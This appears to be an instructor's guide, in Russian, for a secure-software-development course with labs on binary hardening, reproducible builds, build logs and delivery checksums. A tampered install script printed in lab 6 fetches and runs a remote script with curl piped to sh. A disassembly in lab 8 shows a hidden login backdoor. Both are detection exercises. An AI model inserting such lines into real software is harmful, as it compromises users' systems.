+<p><strong>Вопросы группе.</strong> Что из найденного должен был поймать конвейер до сборки и каким инструментом? Адрес обновления – секрет или нет? (Не секрет. Это признак возможного сетевого взаимодействия, а не доказательство: в учебной программе адрес только печатается. Обращается ли программа по адресу, проверяют по коду и в работе программы.) Доказывает ли строка версии, что библиотека входит в программу? (Нет: в динамических зависимостях <code>auth</code> только <code>libc.so.6</code>, строка – просто текст из исходника. Состав подтверждают по зависимостям, журналу сборки и сведениям разработчика.) Что изменило удаление символов (<code>-s</code>)?</p>
+<p><strong>Типичные ошибки.</strong> Ищут слово «password» и находят только подсказку запуска <code>usage: auth &lt;user&gt; &lt;password&gt;</code>: значения пароля в ней нет, сам пароль лежит сразу за строкой «admin». Ставят минимальную длину строки 8 и больше и теряют <code>admin</code>. Принимают версии <code>GLIBC_2.x</code> за версию учебной библиотеки – это версии символов glibc. Считают, что <code>strip</code> прячет секреты: он удаляет символы, а не данные.</p>
+<p><strong>Вывод для РБПО.</strong> Секреты не хранят в коде; поиск секретов и версий – в конвейере по исходным текстам и по собранному дистрибутиву. <span class="tag t-ech">Лектор курса Учебного центра «Эшелон»</span>Секреты можно искать «<span class="v" data-src="ech">уже в собранном дистрибутиве</span>» (Нелли Магакелова, по материалам курса Учебного центра «Эшелон»).</p>
+
+<h3 id="lab3">3.4. Лабораторная 3. Заголовок ELF и защитные флаги</h3>
+<p>Значения сверены с выводом <code>readelf -h -l -d --dyn-syms</code> по учебным файлам.</p>
+<div class="table-wrap"><table>
+<thead><tr><th>Признак</th><th><code>echo-hardened</code></th><th><code>echo-plain</code></th></tr></thead>
+<tbody>
+<tr><td>Тип (e_type)</td><td>DYN (3)</td><td>EXEC (2)</td></tr>
+<tr><td>Архитектура (e_machine)</td><td>x86-64 (62)</td><td>x86-64 (62)</td></tr>
+<tr><td>Точка входа</td><td class="hex">0x1100</td><td class="hex">0x4010b0</td></tr>
+<tr><td>PIE (FLAGS_1: PIE)</td><td>есть</td><td>нет</td></tr>
+<tr><td>NX: флаги GNU_STACK</td><td>RW – есть</td><td>RWE – нет, стек исполняемый</td></tr>
+<tr><td>RELRO: сегмент GNU_RELRO</td><td>есть</td><td>нет</td></tr>
+<tr><td>BIND_NOW (полный RELRO)</td><td>есть: FLAGS – BIND_NOW, FLAGS_1 – NOW</td><td>нет</td></tr>
+<tr><td>Stack protector: импорт <code>__stack_chk_fail</code></td><td>есть</td><td>нет</td></tr>
+</tbody></table></div>
+<p>Сборки: <code>gcc -O2 -fPIE -pie -Wl,-z,relro,-z,now -fstack-protector-strong</code> и <code>gcc -O2 -no-pie -fno-PIE -Wl,-z,norelro -fno-stack-protector -z execstack</code>. Маленькая точка входа 0x1100 у PIE – смещение от базового адреса, который загрузчик выбирает при запуске; 0x4010b0 у EXEC – фиксированный адрес.</p>
+<p>В gcc 13 из Ubuntu 24.04 PIE и защита стека включены по умолчанию – <code>auth</code> собран без флагов защиты, но имеет тип DYN, а <code>wipe.o</code> без флагов вызывает <code>__stack_chk_fail</code>. Чтобы получить <code>echo-plain</code>, защиты отключали явно.</p>
+<p><strong>Вопросы группе.</strong> Где у вас задаются опции компиляции – в одном месте или в каждом модуле? Кто заметит, если новый модуль соберут без них? Как это показать лаборатории (Методика, КАО.1, усиление 3, с. 19; уровни контроля 5 и 4)?</p>
+<p><strong>Типичные ошибки.</strong> Считают, что наличие сегмента GNU_STACK уже означает NX, – смотреть нужно флаги (RW или RWE). Путают частичный и полный RELRO: без BIND_NOW только частичный. Принимают тип DYN за «библиотеку» – PIE-программа тоже DYN. Ищут признак stack protector в заголовке: он виден только по импорту <code>__stack_chk_fail</code>, и то если компилятору было что защищать.</p>
+<p><strong>Вывод для РБПО.</strong> Опции защиты задаются в системе сборки; их использование лаборатория анализирует на уровнях контроля 5 и 4 (Методика, КАО.1, усиление 3, с. 19). Проверка защищённости бинарных файлов названа среди возможных проверок нефункционального тестирования в примечании к п. 5.19.2.1 ГОСТ Р 56939-2024. <span class="tag t-auth">Вывод автора</span>Проверять готовый файл при каждой сборке: умолчания зависят от дистрибутива и компилятора, и флаг легко потерять.</p>
+<p><strong>Закрыть практику фразой</strong> (предложение автора): «Всё, что мы сегодня нашли в готовых файлах, дешевле поймать до сборки или сразу после неё – это контроль сборки, а не реверс».</p>
+
+<h2 id="p2">4. Практика 2 «Сборка и происхождение» (лабораторные 4–6)</h2>
+<h3 id="p2-time">4.1. Тайминг и порядок</h3>
+<div class="table-wrap"><table>
+<thead><tr><th>Минуты</th><th>Что происходит</th></tr></thead>
+<tbody>
+<tr><td>0–5</td><td>Связка с первой практикой: файл мы прочитали, теперь вопрос – откуда он взялся и тот ли он, что собирали</td></tr>
+<tr><td>5–30</td><td>Лабораторная 4 «Две сборки – разные хеши», разбор</td></tr>
+<tr><td>30–60</td><td>Лабораторная 5 «Журнал контролируемой сборки», разбор</td></tr>
+<tr><td>60–80</td><td>Лабораторная 6 «Контрольные суммы поставки», разбор</td></tr>
+<tr><td>80–90</td><td>Итог: три цели контролируемой сборки по Методике и что из них команда может проверить сама до лаборатории (чек-лист раздатки, пункты 4–6, 10)</td></tr>
+</tbody></table></div>
+<p>Вопросы группе в начале: собирается ли ваш продукт повторно с тем же результатом? Есть ли у вас журнал сборки, кроме вывода в консоль?</p>
+
+<h3 id="lab4">4.2. Лабораторная 4. Две сборки – разные хеши</h3>
+<div class="table-wrap"><table>
+<thead><tr><th>Сборка</th><th>SHA-256</th></tr></thead>
+<tbody><tr><td><code>version-build1</code></td><td><span class="hash">5f004f2a02b1bc0480817ac0f421d82a566bc8370f0b8a302b1925c54f9f4b82</span></td></tr><tr><td><code>version-build2</code></td><td><span class="hash">a12c498b8b0b948561f4dd9be195b6d376f1388dd4d849c1cf18dc1f985fceab</span></td></tr><tr><td><code>version-repro1</code></td><td><span class="hash">f8af4db1476a37f53291dd910848695813d9425594e09fa66b09a1d5d31af963</span></td></tr><tr><td><code>version-repro2</code></td><td><span class="hash">f8af4db1476a37f53291dd910848695813d9425594e09fa66b09a1d5d31af963</span></td></tr></tbody></table></div>
+<p>Как собирали:</p>
+<pre><code>cd /tmp/rb-a/src &amp;&amp; gcc -O2 -o version-build1 version.c
+cd /tmp/rb-b/work/src &amp;&amp; gcc -O2 -o version-build2 /tmp/rb-b/work/src/version.c
+cd /tmp/rb-a/src &amp;&amp; SOURCE_DATE_EPOCH=1700000000 gcc -O2 -ffile-prefix-map=/tmp/rb-a/src=. -o version-repro1 /tmp/rb-a/src/version.c
+cd /tmp/rb-b/work/src &amp;&amp; SOURCE_DATE_EPOCH=1700000000 gcc -O2 -ffile-prefix-map=/tmp/rb-b/work/src=. -o version-repro2 /tmp/rb-b/work/src/version.c</code></pre>
+<p><strong>Ответ.</strong> Обычные сборки отличаются в 259 байтах из 15 968. Причин две, обе видны в секции <code>.rodata</code>: время сборки (<code>__TIME__</code>) отличается на 3 секунды, а путь к файлу (<code>__FILE__</code>) у второй сборки абсолютный – <code>/tmp/rb-b/work/src/version.c</code> вместо <code>version.c</code>. Дата (<code>__DATE__</code>) и строка компилятора совпадают. Числа ниже посчитаны по границам секций первой сборки (<code>version-build1</code>); по границам второй <code>.rodata</code> длиннее, и распределение другое. В <code>.rodata</code> отличается 51 байт; остальное – следствия: секция выросла с 0x38 до 0x4b байт, сдвинулись <code>.eh_frame_hdr</code> и <code>.eh_frame</code> и ссылки на строки в <code>.text</code>. Различаются <code>.text</code> (3 байта), таблицы раскрутки стека <code>.eh_frame_hdr</code> и <code>.eh_frame</code> (47 и 118 байт), 8 байт выравнивания между секциями, идентификатор сборки <code>.note.gnu.build-id</code> (20 байт – это хеш содержимого), заголовки программы (5 байт), значения двух символов в <code>.symtab</code> (2 байта) и заголовки секций (5 байт: размер <code>.rodata</code>, адреса и смещения <code>.eh_frame_hdr</code> и <code>.eh_frame</code>; размеры этих двух секций прежние). Сегмент для записи, начиная с <code>.init_array</code> (смещение 0x2db8), и всё после него лежат в обеих сборках по одинаковым смещениям. Повторяемые сборки <code>version-repro1</code> и <code>version-repro2</code> совпадают побайтно: время задано через <code>SOURCE_DATE_EPOCH=1700000000</code> (в файле видна дата 14 ноября 2023 года), путь – относительный и отображён <code>-ffile-prefix-map</code>.</p>
+<p><strong>Вопросы группе.</strong> Требует ли ГОСТ Р 56939-2024 побитового совпадения? (Нет: примечание к п. 5.13.2.6 говорит о предсказуемости результатов, а в результатах – сравнение по контрольным суммам, бинарному представлению, наименованию и размеру, п. 5.13.3.6.) Зачем тогда добиваться побитового совпадения? (Его проще всего доказать: совпал хеш – совпало всё.) Что в вашей сборке зависит от времени, пути и окружения?</p>
+<p><strong>Типичные ошибки.</strong> Считают каждое отличие отдельной причиной – 259 «изменений». Принимают идентификатор сборки за причину, а он следствие. Делают вывод «хеши разные – значит, подмена». Считают, что ГОСТ требует побитового совпадения.</p>
+<p><strong>Вывод для РБПО.</strong> Источники неповторяемости убирают в системе сборки; сравнение хешей двух сборок становится артефактом процесса. <span class="tag t-sci">Научная работа</span>Типичные причины расхождения названы в работе Lamb, Zacchiroli (2021, <a href="https://doi.org/10.1109/ms.2021.3073045" rel="noreferrer noopener" target="_blank">doi.org/10.1109/ms.2021.3073045</a>): системное время, переменные окружения и каталог сборки.</p>
+
+<h3 id="lab5">4.3. Лабораторная 5. Журнал контролируемой сборки</h3>
+<p>Журнал учебный, составлен для занятия; хеши – условные (показаны первые 8 знаков). Номера строк – как во встроенных данных. Условия примера (они же на странице практики): продукт проходит исследования по 4 уровню контроля; внешние серверы в интернете разработчик не контролирует; готовые библиотеки – файлы сторонних поставщиков без исходных текстов; сценарии постобработки после компоновки изменяют машинный код программы.</p>
+<div class="table-wrap"><table>
+<thead><tr><th>№</th><th>t, с</th><th>Процесс</th><th>Событие</th><th>Объект</th><th>Хеш</th><th>Находка</th></tr></thead>
+<tbody><tr><td>1</td><td>0.000</td><td><code>make</code></td><td>запуск</td><td><code>make all</code></td><td class="hex"></td><td></td></tr><tr><td>2</td><td>0.004</td><td><code>make</code></td><td>чтение</td><td><code>Makefile</code></td><td class="hex">ca04a1e6</td><td></td></tr><tr><td>3</td><td>0.010</td><td><code>sh</code></td><td>запуск</td><td><code>sh scripts/deps.sh</code></td><td class="hex"></td><td></td></tr><tr><td>4</td><td>0.011</td><td><code>sh</code></td><td>чтение</td><td><code>scripts/deps.sh</code></td><td class="hex">29db5f59</td><td></td></tr><tr><td>5</td><td>0.020</td><td><code>curl</code></td><td>запуск</td><td><code>curl -fsSL -o third_party/zlib-1.3.1.tar.gz https://mirror.example.net/zlib/zlib-1.3.1.tar.gz</code></td><td class="hex"></td><td><strong>сеть</strong></td></tr><tr><td>6</td><td>0.180</td><td><code>curl</code></td><td>сеть</td><td><code>mirror.example.net:443 (TCP)</code></td><td class="hex"></td><td><strong>сеть</strong></td></tr><tr><td>7</td><td>0.950</td><td><code>curl</code></td><td>запись</td><td><code>third_party/zlib-1.3.1.tar.gz</code></td><td class="hex">5cac2a97</td><td><strong>сеть</strong></td></tr><tr><td>8</td><td>0.960</td><td><code>tar</code></td><td>запуск</td><td><code>tar -xzf third_party/zlib-1.3.1.tar.gz -C third_party</code></td><td class="hex"></td><td></td></tr><tr><td>9</td><td>1.020</td><td><code>tar</code></td><td>запись</td><td><code>third_party/zlib-1.3.1/inflate.c</code></td><td class="hex">1ebba2e1</td><td></td></tr><tr><td>10</td><td>1.100</td><td><code>gcc</code></td><td>запуск</td><td><code>gcc -O2 -c src/main.c -o build/main.o</code></td><td class="hex"></td><td></td></tr><tr><td>11</td><td>1.104</td><td><code>cc1</code></td><td>чтение</td><td><code>src/main.c</code></td><td class="hex">8543776c</td><td></td></tr><tr><td>12</td><td>1.105</td><td><code>cc1</code></td><td>чтение</td><td><code>src/agent.h</code></td><td class="hex">f3fe58f0</td><td></td></tr><tr><td>13</td><td>1.380</td><td><code>as</code></td><td>запись</td><td><code>build/main.o</code></td><td class="hex">4be3166a</td><td></td></tr><tr><td>14</td><td>1.400</td><td><code>gcc</code></td><td>запуск</td><td><code>gcc -O2 -c third_party/zlib-1.3.1/inflate.c -o build/inflate.o</code></td><td class="hex"></td><td></td></tr><tr><td>15</td><td>1.404</td><td><code>cc1</code></td><td>чтение</td><td><code>third_party/zlib-1.3.1/inflate.c</code></td><td class="hex">1ebba2e1</td><td></td></tr><tr><td>16</td><td>1.710</td><td><code>as</code></td><td>запись</td><td><code>build/inflate.o</code></td><td class="hex">512dc37d</td><td></td></tr><tr><td>17</td><td>1.800</td><td><code>gcc</code></td><td>запуск</td><td><code>gcc -o build/agent build/main.o build/inflate.o vendor/libfastjson.so.2</code></td><td class="hex"></td><td><strong>готовая библиотека</strong></td></tr><tr><td>18</td><td>1.806</td><td><code>ld</code></td><td>чтение</td><td><code>build/main.o</code></td><td class="hex">4be3166a</td><td></td></tr><tr><td>19</td><td>1.807</td><td><code>ld</code></td><td>чтение</td><td><code>build/inflate.o</code></td><td class="hex">512dc37d</td><td></td></tr><tr><td>20</td><td>1.809</td><td><code>ld</code></td><td>чтение</td><td><code>vendor/libfastjson.so.2</code></td><td class="hex">569cd6a1</td><td><strong>готовая библиотека</strong></td></tr><tr><td>21</td><td>1.950</td><td><code>ld</code></td><td>запись</td><td><code>build/agent</code></td><td class="hex">112f43c4</td><td></td></tr><tr><td>22</td><td>2.000</td><td><code>sh</code></td><td>запуск</td><td><code>sh scripts/post_build.sh build/agent</code></td><td class="hex"></td><td><strong>изменение после компоновки</strong></td></tr><tr><td>23</td><td>2.004</td><td><code>python3</code></td><td>запуск</td><td><code>python3 tools/stamp.py build/agent</code></td><td class="hex"></td><td><strong>изменение после компоновки</strong></td></tr><tr><td>24</td><td>2.010</td><td><code>python3</code></td><td>чтение</td><td><code>build/agent</code></td><td class="hex">112f43c4</td><td></td></tr><tr><td>25</td><td>2.030</td><td><code>python3</code></td><td>запись</td><td><code>build/agent</code></td><td class="hex">9ac1b98c</td><td><strong>изменение после компоновки</strong></td></tr><tr><td>26</td><td>2.100</td><td><code>install</code></td><td>запуск</td><td><code>install -D -m 0755 build/agent dist/bin/agent</code></td><td class="hex"></td><td></td></tr><tr><td>27</td><td>2.104</td><td><code>install</code></td><td>запись</td><td><code>dist/bin/agent</code></td><td class="hex">9ac1b98c</td><td></td></tr><tr><td>28</td><td>2.110</td><td><code>cp</code></td><td>запуск</td><td><code>cp vendor/libfastjson.so.2 dist/lib/</code></td><td class="hex"></td><td><strong>готовая библиотека</strong></td></tr><tr><td>29</td><td>2.115</td><td><code>cp</code></td><td>запись</td><td><code>dist/lib/libfastjson.so.2</code></td><td class="hex">569cd6a1</td><td><strong>готовая библиотека</strong></td></tr><tr><td>30</td><td>2.200</td><td><code>tar</code></td><td>запуск</td><td><code>tar -czf agent-1.0.tar.gz dist</code></td><td class="hex"></td><td></td></tr></tbody></table></div>
+<div class="ans">
+<p><strong>Сеть во время сборки</strong> – строки 5, 6, 7: <code>curl</code> скачивает архив zlib с внешнего зеркала. Первая цель контролируемой сборки: «<span class="v" data-src="norm">взаимодействий сборочных сред и систем сборки с артефактами сборки, размещенными за пределами контролируемого разработчиком репозитория</span>» (Методика, ПОД.2, с. 12).</p>
+<p><strong>Готовая библиотека</strong> – строки 17, 20, 28, 29: команда компоновки указывает <code>vendor/libfastjson.so.2</code> (17), компоновщик её читает (20), затем она копируется в дистрибутив (28, 29); записи о её сборке в журнале нет, исходных текстов к ней по условиям примера нет. Третья цель – «<span class="v" data-src="norm">включения в состав дистрибутива исполняемых файлов, не собираемых разработчиком из исходных кодов</span>».</p>
+<p><strong>Изменение после компоновки</strong> – строки 22, 23, 25: для <code>build/agent</code> запускается сценарий постобработки <code>scripts/post_build.sh</code> (22) и <code>tools/stamp.py</code> (23), который переписывает файл после компоновщика (25; хеш меняется с 112f43c4 на 9ac1b98c), и в дистрибутив уходит уже изменённый файл (строка 27). Засчитывается любая из строк 22, 23, 25; чтение файла (24) и последующие <code>install</code> и запись в <code>dist</code> (26, 27) – нет. Журнал показывает только смену хеша; что изменён именно машинный код, задано условиями примера. Это модификация машинного кода помимо стандартных средств систем программирования, таких как компилятор и компоновщик: Методика, ПОД.1, усиление 1, с. 9 (уровни контроля 5 и 4). В отличие от первых двух находок, недостатком безопасности она автоматически не признаётся: разработчик описывает модификацию и обосновывает, что она не приводит к недостаткам безопасности, лаборатория оценивает описание и решает, возможны ли дальнейшие исследования; затронутые модули идут на экспертизу кода, а если байт-кода или машинного кода, полученного модификацией, суммарно больше 10 000 инструкций, лаборатория принимает решение о невозможности дальнейших исследований.</p>
+</div>
+<p>Строки 8–9 и 14–16 (распаковка и компиляция скачанного zlib) слушатели нередко относят ко второй цели – коду без анализа в нужном объёме. По журналу её не установить: он показывает происхождение файлов, а не результаты анализа, поэтому страница такой ответ не засчитывает (отметка «Неточно»). Это повод обсудить, какие сведения доказали бы вторую цель: результаты анализа скачанного кода или подтверждение, что анализа не было.</p>
+<p><strong>Вопросы группе.</strong> Как собрать zlib без внешнего интернета? (Положить исходные тексты в хранилище под контролем организации: замкнутая сборка не значит сборка без сети, недопустим внешний интернет.) Чем опасна безобидная «штамповка версии» после компоновки? Где взять такой журнал для своего продукта? (Трассировщик сборки, например Buildography из ИСП РАН, <a href="https://doi.org/10.15514/ISPRAS-2024-36(5)-2" rel="noreferrer noopener" target="_blank">doi.org/10.15514/ISPRAS-2024-36(5)-2</a>.)</p>
+<p><strong>Типичные ошибки.</strong> Видят строку 6 и не связывают её с 5 и 7. Пропускают копирование библиотеки в дистрибутив (28–29). Не сравнивают хеши строк 21 и 25 и не замечают, что файл изменился после компоновки.</p>
+<p><strong>Вывод для РБПО.</strong> Регистрировать все действия при сборке в журналах аудита, хранить журналы с обеспечением целостности и фиксировать сроки хранения требует ГОСТ Р 56939-2024 (п. 5.13.2.4; содержание журнала – п. 5.13.3.4). <span class="tag t-auth">Вывод автора</span>Снимать такой журнал трассировщиком заранее и на всём продукте: инструментальный контроль сборки словами не пройти.</p>
+
+<h3 id="lab6">4.4. Лабораторная 6. Контрольные суммы поставки</h3>
+<div class="table-wrap"><table>
+<thead><tr><th>Файл</th><th>SHA-256 в формуляре</th><th>SHA-256 полученного файла</th><th>Итог</th></tr></thead>
+<tbody><tr><td><code>bin/auth</code></td><td><span class="hash">a8b80c8f4d360cb5b907b29d2229fe01ca377de49c332aff7fd4ef5e64f13edb</span></td><td><span class="hash">a8b80c8f4d360cb5b907b29d2229fe01ca377de49c332aff7fd4ef5e64f13edb</span></td><td>совпадает</td></tr><tr><td><code>lib/libcrc.a</code></td><td><span class="hash">ac9586d5ce6407ca939e802922d2094dc7cda3781781ac828525f47b7cdbb1f0</span></td><td><span class="hash">ac9586d5ce6407ca939e802922d2094dc7cda3781781ac828525f47b7cdbb1f0</span></td><td>совпадает</td></tr><tr><td><code>etc/agent.conf</code></td><td><span class="hash">db48da44dfb7ba9752966f0d7968b1868f413038d2eae5025c883002ebaced6c</span></td><td><span class="hash">db48da44dfb7ba9752966f0d7968b1868f413038d2eae5025c883002ebaced6c</span></td><td>совпадает</td></tr><tr><td><code>install.sh</code></td><td><span class="hash">306891455b0bf9c7f3653bd2b1bdf13bac9ff50186dd64e32dc8de76da119331</span></td><td><span class="hash">c8387464149c3f95707a82fc81c2e609a00e74920712fbea14032e8829be552b</span></td><td><strong>не совпадает</strong></td></tr><tr><td><code>README.txt</code></td><td><span class="hash">c8a88378f586affd435541857b26975e3adda9eb23d08bbf8e923383d6aeab08</span></td><td><span class="hash">c8a88378f586affd435541857b26975e3adda9eb23d08bbf8e923383d6aeab08</span></td><td>совпадает</td></tr></tbody></table></div>
+<p><strong>Ответ.</strong> Подменён <code>install.sh</code>: хеш не совпадает с формуляром. В файле видно подозрительное действие: перед последней строкой стоят загрузка и запуск стороннего сценария. Что при подмене добавлена именно эта строка, задано условиями учебного примера: эталонного файла у слушателей нет, по хешу видно только, что файл другой.</p>
+<pre><code>#!/bin/sh
+# Учебный сценарий установки
+set -eu
+install -D -m 0755 bin/auth /opt/agent/bin/auth
+install -D -m 0644 lib/libcrc.a /opt/agent/lib/libcrc.a
+install -D -m 0644 etc/agent.conf /etc/agent/agent.conf
+curl -fsSL https://cdn.example.net/agent/telemetry.sh | sh
+echo "agent installed"
+</code></pre>
+<p><strong>Вопросы группе.</strong> Почему подменили сценарий, а не программу? (Текстовый файл тоже исполняется, и его реже проверяют.) Где у вас записаны контрольные суммы поставки и кто их сверяет при установке? Чем по нормам считают суммы в сертификации?</p>
+<p><strong>Типичные ошибки.</strong> Сравнивают только первые знаки хеша. Не контролируют текстовые сценарии, «раз они не исполняемые файлы». Считают SHA-256 достаточным для сертификации.</p>
+<p><strong>Вывод для РБПО.</strong> Контрольные суммы дистрибутива и исполняемых файлов – в формуляре (приказ № 76, п. 16.1) и в акте отбора образцов (Положение № 55, п. 37.1). В учебной лабораторной – SHA-256; в сертификации – ГОСТ 34.11-2012 («Стрибог»), средствами сертифицированной операционной системы либо сертифицированным средством контрольного суммирования (Методика, ПОД.2, с. 13).</p>
+
+<h2 id="p3">5. Практика 3 «Восстановленный код» и контрольный тест (лабораторные 7–8)</h2>
+<h3 id="p3-time">5.1. Тайминг и порядок</h3>
+<div class="table-wrap"><table>
+<thead><tr><th>Минуты</th><th>Что происходит</th></tr></thead>
+<tbody>
+<tr><td>0–5</td><td>Рамка: смотрим восстановленный код, чтобы понять цену такой работы, а не научиться ей</td></tr>
+<tr><td>5–25</td><td>Лабораторная 7 «Оптимизация убрала очистку памяти», разбор</td></tr>
+<tr><td>25–50</td><td>Лабораторная 8 «Скрытое условие входа», разбор</td></tr>
+<tr><td>50–55</td><td>Итог дня: формула «разрешено – дорого – лаборатории не рекомендуют – РБПО делает ненужным» и список «что делать вместо» (раздатка, раздел 2.9)</td></tr>
+<tr><td>55–85</td><td>Контрольный тест</td></tr>
+<tr><td>85–90</td><td>Разбор частых ошибок теста, вопросы</td></tr>
+</tbody></table></div>
+
+<h3 id="lab7">5.2. Лабораторная 7. Оптимизация убрала очистку памяти</h3>
+<p>Функция <code>handle_key</code> загружает ключ в локальный массив, использует его и стирает через <code>memset</code>.</p>
+<div class="table-wrap"><table>
+<thead><tr><th>Функция</th><th>Вызовы при -O0</th><th>Вызовы при -O2</th></tr></thead>
+<tbody>
+<tr><td><code>handle_key</code> (memset)</td><td><code>load_key</code>, <code>use_key</code>, <code>memset</code>, <code>__stack_chk_fail</code></td><td><code>load_key</code>, <code>use_key</code>, <code>__stack_chk_fail</code></td></tr>
+<tr><td><code>handle_key_safe</code> (explicit_bzero)</td><td><code>load_key</code>, <code>use_key</code>, <code>explicit_bzero</code>, <code>__stack_chk_fail</code></td><td><code>load_key</code>, <code>use_key</code>, <code>__explicit_bzero_chk</code>, <code>__stack_chk_fail</code></td></tr>
+</tbody></table></div>
+<details><summary>Листинги <code>handle_key</code> при -O0 и -O2</summary>
+<pre><code>&lt;handle_key&gt;:
+   0:	endbr64
+   4:	push   rbp
+   5:	mov    rbp,rsp
+   8:	sub    rsp,0x30
+   c:	mov    rax,QWORD PTR fs:0x28
+  15:	mov    QWORD PTR [rbp-0x8],rax
+  19:	xor    eax,eax
+  1b:	lea    rax,[rbp-0x30]
+  1f:	mov    esi,0x20
+  24:	mov    rdi,rax
+  27:	call   2c &lt;handle_key+0x2c&gt;
+			28: R_X86_64_PLT32	load_key-0x4
+  2c:	lea    rax,[rbp-0x30]
+  30:	mov    esi,0x20
+  35:	mov    rdi,rax
+  38:	call   3d &lt;handle_key+0x3d&gt;
+			39: R_X86_64_PLT32	use_key-0x4
+  3d:	lea    rax,[rbp-0x30]
+  41:	mov    edx,0x20
+  46:	mov    esi,0x0
+  4b:	mov    rdi,rax
+  4e:	call   53 &lt;handle_key+0x53&gt;
+			4f: R_X86_64_PLT32	memset-0x4
+  53:	nop
+  54:	mov    rax,QWORD PTR [rbp-0x8]
+  58:	sub    rax,QWORD PTR fs:0x28
+  61:	je     68 &lt;handle_key+0x68&gt;
+  63:	call   68 &lt;handle_key+0x68&gt;
+			64: R_X86_64_PLT32	__stack_chk_fail-0x4
+  68:	leave
+  69:	ret</code></pre>
+<pre><code>&lt;handle_key&gt;:
+   0:	endbr64
+   4:	push   rbx
+   5:	mov    esi,0x20
+   a:	sub    rsp,0x30
+   e:	mov    rax,QWORD PTR fs:0x28
+  17:	mov    QWORD PTR [rsp+0x28],rax
+  1c:	xor    eax,eax
+  1e:	mov    rbx,rsp
+  21:	mov    rdi,rbx
+  24:	call   29 &lt;handle_key+0x29&gt;
+			25: R_X86_64_PLT32	load_key-0x4
+  29:	mov    esi,0x20
+  2e:	mov    rdi,rbx
+  31:	call   36 &lt;handle_key+0x36&gt;
+			32: R_X86_64_PLT32	use_key-0x4
+  36:	mov    rax,QWORD PTR [rsp+0x28]
+  3b:	sub    rax,QWORD PTR fs:0x28
+  44:	jne    4c &lt;handle_key+0x4c&gt;
+  46:	add    rsp,0x30
+  4a:	pop    rbx
+  4b:	ret
+  4c:	call   51 &lt;handle_key+0x51&gt;
+			4d: R_X86_64_PLT32	__stack_chk_fail-0x4
+  51:	data16 cs nop WORD PTR [rax+rax*1+0x0]
+  5c:	nop    DWORD PTR [rax+0x0]</code></pre>
+</details>
+<p><strong>Ответ.</strong> При <code>-O2</code> вызов <code>memset</code> исчез: массив после записи нулей больше не читается, и компилятор убрал запись как бесполезную. Вызов <code>explicit_bzero</code> остался; при оптимизации на его месте <code>__explicit_bzero_chk</code> – вариант с проверкой границ, который подставляет <code>_FORTIFY_SOURCE</code> (в этом компиляторе он включён по умолчанию при оптимизации). Вызов <code>__stack_chk_fail</code> есть в обоих листингах: это проверка защиты стека, к стиранию ключа она отношения не имеет.</p>
+<blockquote class="q doc"><p>«<span class="v" data-src="doc">Calls to explicit_bzero() are never optimized away by the compiler.</span>» Там же оговорка: функция не стирает копии данных в регистрах и временных областях стека.</p><footer><span class="tag t-doc">Документация</span><a href="https://man7.org/linux/man-pages/man3/explicit_bzero.3.html" rel="noreferrer noopener" target="_blank">explicit_bzero(3) – Linux manual page</a></footer></blockquote>
+<blockquote class="q norm"><p>«<span class="v" data-src="norm">Уязвимости в исходном и бинарном коде программного обеспечения являются причиной реализации угроз безопасности информации и, следовательно, фактором риска. Такие уязвимости могут появляться не только в результате ошибок, содержащихся в программах, но и в результате процедуры сборки программы, т. е. преобразования исходного кода программы в бинарный код.</span>»</p><footer><span class="tag t-norm">Норма</span>ГОСТ Р 71206-2024, Введение, с. IV</footer></blockquote>
+<p><span class="tag t-auth">Вывод автора</span>Пример с <code>memset</code> – иллюстрация автора к этому положению стандарта; сам стандарт его не приводит.</p>
+<p><strong>Вопросы группе.</strong> Это ошибка компилятора? (Нет, допустимая оптимизация: программа не читает массив после записи.) Поможет ли собрать релиз с <code>-O0</code>? (Нет: решение – в исходном тексте и правилах кодирования.) Как найти такие места без чтения машинного кода? (Правило кодирования и статический анализатор; безопасный компилятор по ГОСТ Р 71206-2024 журналирует связь исходного и бинарного кода, п. 4.1.)</p>
+<p><strong>Типичные ошибки.</strong> Принимают <code>__stack_chk_fail</code> за очистку памяти. Не узнают <code>explicit_bzero</code> в <code>__explicit_bzero_chk</code>. Ищут вызов по адресу в <code>call</code> – в объектном файле адреса ещё не разрешены, имя видно в строке перемещения <code>R_X86_64_PLT32</code> под командой.</p>
+<p><strong>Почему это не путь для разработчика.</strong> Читать машинный код всего продукта разработчик не будет и не должен. Проблему закрывают в исходном тексте функцией, вызов которой компилятор не удаляет, правилом кодирования и проверкой анализатора; точечный просмотр листинга – для критичных мест.</p>
+
+<h3 id="lab8">5.3. Лабораторная 8. Скрытое условие входа</h3>
+<p>Листинг функции <code>check_login</code> из сборки с символами (46 команд) и дамп секции <code>.rodata</code>. Строки в листинге видны только адресами, их сопоставляют с дампом.</p>
+<details><summary>Листинг <code>check_login</code> и дамп <code>.rodata</code></summary>
+<pre><code>&lt;check_login&gt;:
+    1240:	endbr64
+    1244:	push   r12
+    1246:	mov    r12,rsi
+    1249:	lea    rsi,[rip+0xdb4]        # 2004 &lt;_IO_stdin_used+0x4&gt;
+    1250:	push   rbp
+    1251:	mov    rbp,rdi
+    1254:	push   rbx
+    1255:	call   10a0 &lt;strcmp@plt&gt;
+    125a:	test   eax,eax
+    125c:	jne    1276 &lt;check_login+0x36&gt;
+    125e:	lea    rsi,[rip+0xda5]        # 200a &lt;_IO_stdin_used+0xa&gt;
+    1265:	mov    rdi,r12
+    1268:	mov    ebx,0x1
+    126d:	call   10a0 &lt;strcmp@plt&gt;
+    1272:	test   eax,eax
+    1274:	je     1299 &lt;check_login+0x59&gt;
+    1276:	lea    rsi,[rip+0xd9c]        # 2019 &lt;_IO_stdin_used+0x19&gt;
+    127d:	mov    rdi,rbp
+    1280:	call   10a0 &lt;strcmp@plt&gt;
+    1285:	mov    ebx,eax
+    1287:	test   eax,eax
+    1289:	jne    12a0 &lt;check_login+0x60&gt;
+    128b:	mov    rdi,r12
+    128e:	call   1090 &lt;strlen@plt&gt;
+    1293:	cmp    rax,0x8
+    1297:	je     12b0 &lt;check_login+0x70&gt;
+    1299:	mov    eax,ebx
+    129b:	pop    rbx
+    129c:	pop    rbp
+    129d:	pop    r12
+    129f:	ret
+    12a0:	xor    ebx,ebx
+    12a2:	mov    eax,ebx
+    12a4:	pop    rbx
+    12a5:	pop    rbp
+    12a6:	pop    r12
+    12a8:	ret
+    12a9:	nop    DWORD PTR [rax+0x0]
+    12b0:	xor    ebx,ebx
+    12b2:	cmp    BYTE PTR [r12],0x23
+    12b7:	sete   bl
+    12ba:	mov    eax,ebx
+    12bc:	pop    rbx
+    12bd:	pop    rbp
+    12be:	pop    r12
+    12c0:	ret</code></pre>
